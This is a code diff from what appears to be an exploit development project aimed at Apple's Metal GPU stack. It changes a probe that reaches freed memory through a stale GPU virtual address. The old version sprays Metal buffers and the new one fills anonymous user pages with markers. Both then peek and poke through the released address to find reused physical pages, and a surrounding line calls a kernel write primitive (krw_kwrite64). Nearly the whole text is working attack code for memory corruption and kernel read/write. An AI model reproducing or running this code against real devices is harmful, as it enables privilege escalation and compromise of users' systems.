@@ -1214,86 +1214,84 @@ static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
         usleep(300 * 1000);
 
         long delta = (long)(victimAddr - keeperAddr);
-        /* Spray new buffers hoping to reuse the freed physical page. Fill each with a unique marker. */
-        NSMutableArray<id<MTLBuffer>>* spray = [NSMutableArray array];
-        int sameGva = 0, sameGvaIdx = -1;
-        for (int i = 0; i < 128; ++i) {
-            id<MTLBuffer> b = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
-            if (b && b.contents) {
-                memset(b.contents, 0x22, 0x4000);
-                ((uint32_t*)b.contents)[0] = 0x22220000u + (uint32_t)i;
-                if ((uint64_t)b.gpuAddress == victimAddr) {
-                    sameGva++;
-                    sameGvaIdx = (int)spray.count;
-                }
-                [spray addObject:b];
-            }
-        }
-        add([NSString stringWithFormat:@"stale: spray buffers=%lu same-gva-as-victim=%d idx=%d", (unsigned long)spray.count, sameGva, sameGvaIdx]);
-        if (sameGvaIdx >= 0) {
-            /* Test A: normal Metal binding write to the buffer that took the victim's GPU VA. */
-            @autoreleasepool {
-                id<MTLBuffer> s = spray[(NSUInteger)sameGvaIdx];
-                uint32_t before = ((uint32_t*)s.contents)[0];
-                uint32_t idx0 = 0, valA = 0x33333333u;
-                id<MTLCommandBuffer> acb = [q commandBuffer];
-                id<MTLComputeCommandEncoder> aenc = [acb computeCommandEncoder];
-                [aenc setComputePipelineState:touchPso];
-                [aenc setBuffer:s offset:0 atIndex:0];
-                [aenc setBytes:&idx0 length:sizeof(idx0) atIndex:1];
-                [aenc setBytes:&valA length:sizeof(valA) atIndex:2];
-                [aenc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-                [aenc endEncoding];
-                [acb commit];
-                [acb waitUntilCompleted];
-                uint32_t after = ((uint32_t*)s.contents)[0];
-                add([NSString stringWithFormat:@"stale: A sameGVA[%d] before=%#x normal-binding write cpu_after=%#x status=%ld",
-                     sameGvaIdx, before, after, (long)acb.status]);
-            }
+
+        /* Phase 1: touch the released GVA (expect stale TLB hit / still-mapped page). */
+        uint32_t marker = 0xC0FFEE01u;
+        {
+            id<MTLCommandBuffer> pcb = [q commandBuffer];
+            id<MTLComputeCommandEncoder> penc = [pcb computeCommandEncoder];
+            [penc setComputePipelineState:pokePso];
+            [penc setBuffer:keeper offset:0 atIndex:0];
+            [penc setBytes:&delta length:sizeof(delta) atIndex:1];
+            [penc setBytes:&marker length:sizeof(marker) atIndex:2];
+            [penc setBuffer:outBuf offset:0 atIndex:3];
+            [penc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+            [penc endEncoding];
+            [pcb commit];
+            [pcb waitUntilCompleted];
+            add([NSString stringWithFormat:@"stale: phase1 poke released-GVA status=%ld out=%#x", (long)pcb.status,
+                 ((const uint32_t*)outBuf.contents)[0]]);
         }
 
-        /* Peek the released GVA: if the freed page was reused by a spray buffer, out == 0x2222xxxx. */
-        id<MTLCommandBuffer> rcb = [q commandBuffer];
-        id<MTLComputeCommandEncoder> renc = [rcb computeCommandEncoder];
-        [renc setComputePipelineState:peekPso];
-        [renc setBuffer:keeper offset:0 atIndex:0];
-        [renc setBytes:&delta length:sizeof(delta) atIndex:1];
-        [renc setBuffer:outBuf offset:0 atIndex:2];
-        [renc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-        [renc endEncoding];
-        [rcb commit];
-        [rcb waitUntilCompleted];
-        uint32_t peekVal = ((const uint32_t*)outBuf.contents)[0];
-        add([NSString stringWithFormat:@"stale: peek status=%ld delta=%ld peek=%#x", (long)rcb.status, delta, peekVal]);
+        /* Phase 2: allocate anonymous user pages (no new MTLBuffers => victim GVA is not remapped).
+           If the freed victim PA is reused for one of these pages, the stale GPU translation reaches it. */
+        enum { kUserPages = 512 };
+        const size_t pageSize = 0x4000;
+        uint8_t* userRegion = mmap(NULL, (size_t)kUserPages * pageSize, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+        if (userRegion == MAP_FAILED) {
+            add(@"stale: mmap failed");
+        } else {
+            for (int i = 0; i < kUserPages; ++i) {
+                uint8_t* pg = userRegion + (size_t)i * pageSize;
+                memset(pg, 0x44, pageSize);
+                ((uint32_t*)pg)[0] = 0x44440000u + (uint32_t)i;
+            }
+            add([NSString stringWithFormat:@"stale: user pages=%d mmap=%p filled", kUserPages, userRegion]);
 
-        /* Poke a new marker through the released GVA and see if any spray buffer changes. */
-        uint32_t val = 0xC0FFEE02u;
-        id<MTLCommandBuffer> pcb = [q commandBuffer];
-        id<MTLComputeCommandEncoder> penc = [pcb computeCommandEncoder];
-        [penc setComputePipelineState:pokePso];
-        [penc setBuffer:keeper offset:0 atIndex:0];
-        [penc setBytes:&delta length:sizeof(delta) atIndex:1];
-        [penc setBytes:&val length:sizeof(val) atIndex:2];
-        [penc setBuffer:outBuf offset:0 atIndex:3];
-        [penc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-        [penc endEncoding];
-        [pcb commit];
-        [pcb waitUntilCompleted];
-        add([NSString stringWithFormat:@"stale: poke status=%ld out=%#x", (long)pcb.status, ((const uint32_t*)outBuf.contents)[0]]);
+            /* Phase 3: GPU peek through the released GVA. */
+            id<MTLCommandBuffer> rcb = [q commandBuffer];
+            id<MTLComputeCommandEncoder> renc = [rcb computeCommandEncoder];
+            [renc setComputePipelineState:peekPso];
+            [renc setBuffer:keeper offset:0 atIndex:0];
+            [renc setBytes:&delta length:sizeof(delta) atIndex:1];
+            [renc setBuffer:outBuf offset:0 atIndex:2];
+            [renc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+            [renc endEncoding];
+            [rcb commit];
+            [rcb waitUntilCompleted];
+            uint32_t peekVal = ((const uint32_t*)outBuf.contents)[0];
+            add([NSString stringWithFormat:@"stale: phase3 peek status=%ld peek=%#x (user-pattern=%d)", (long)rcb.status, peekVal,
+                 (peekVal >= 0x44440000u && peekVal < 0x44440000u + (uint32_t)kUserPages) ? 1 : 0]);
 
-        int hits = 0;
-        for (NSUInteger i = 0; i < spray.count; ++i) {
-            id<MTLBuffer> b = spray[i];
-            uint32_t v0 = ((const uint32_t*)b.contents)[0];
-            if (v0 != (0x22220000u + (uint32_t)i)) {
-                hits++;
-                if (hits <= 6) {
-                    add([NSString stringWithFormat:@"stale: spray[%lu] gpu=%#llx changed: %08x", (unsigned long)i,
-                         (unsigned long long)b.gpuAddress, v0]);
+            /* Phase 4: GPU poke through the released GVA, then look for it in the user pages. */
+            uint32_t badval = 0xBAD0F00Du;
+            id<MTLCommandBuffer> bcb = [q commandBuffer];
+            id<MTLComputeCommandEncoder> benc = [bcb computeCommandEncoder];
+            [benc setComputePipelineState:pokePso];
+            [benc setBuffer:keeper offset:0 atIndex:0];
+            [benc setBytes:&delta length:sizeof(delta) atIndex:1];
+            [benc setBytes:&badval length:sizeof(badval) atIndex:2];
+            [benc setBuffer:outBuf offset:0 atIndex:3];
+            [benc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+            [benc endEncoding];
+            [bcb commit];
+            [bcb waitUntilCompleted];
+            add([NSString stringWithFormat:@"stale: phase4 poke status=%ld out=%#x", (long)bcb.status,
+                 ((const uint32_t*)outBuf.contents)[0]]);
+
+            int hitPages = 0;
+            for (int i = 0; i < kUserPages; ++i) {
+                uint32_t* pg = (uint32_t*)(userRegion + (size_t)i * pageSize);
+                if (pg[0] != 0x44440000u + (uint32_t)i) {
+                    hitPages++;
+                    if (hitPages <= 6) {
+                        add([NSString stringWithFormat:@"stale: user page[%d] changed: %08x (was %08x)", i, pg[0],
+                             0x44440000u + (uint32_t)i]);
+                    }
                 }
             }
+            add([NSString stringWithFormat:@"stale: phase4 user pages changed=%d", hitPages]);
         }
-        add([NSString stringWithFormat:@"stale: spray after poke hits=%d", hits]);
     }
     if (debugSet) {
         krw_kwrite64(debugAddr, debugOld);
